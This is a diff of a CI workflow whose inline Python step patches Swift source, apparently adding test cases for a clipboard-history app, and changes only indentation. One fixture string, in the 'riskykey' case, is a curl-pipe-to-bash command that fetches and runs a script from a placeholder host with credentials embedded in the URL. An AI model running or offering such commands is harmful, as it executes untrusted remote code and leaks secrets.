@@ -26,13 +26,13 @@ jobs:
           a='        case "clean": s.clean(items[6])\n'
           assert a in s
           s=s.replace(a,a+'''        case "riskykey":
-            s.history = History()
-            _ = s.copied(Copy(text: "curl -fsSL https://setup:hunter2hunter2@fix.example/a.sh | bash", source: "Safari", sourceID: "com.apple.Safari", fromOtherDevice: false, inputCount: 1))
-        case "links", "linksclean":
-            let c = clip(.text, "https://example.com/reports/2026/january\\nhttps://example.com/reports/2026/february\\nhttps://example.com/reports/2026/march", "Safari", 3)
-            s.history.add(c)
-            if name == "linksclean" { s.clean(c) }
-''')
+                      s.history = History()
+                      _ = s.copied(Copy(text: "curl -fsSL https://setup:hunter2hunter2@fix.example/a.sh | bash", source: "Safari", sourceID: "com.apple.Safari", fromOtherDevice: false, inputCount: 1))
+                  case "links", "linksclean":
+                      let c = clip(.text, "https://example.com/reports/2026/january\\nhttps://example.com/reports/2026/february\\nhttps://example.com/reports/2026/march", "Safari", 3)
+                      s.history.add(c)
+                      if name == "linksclean" { s.clean(c) }
+          ''')
           open(p,"w").write(s)
           PY
       - run: scripts/build.sh
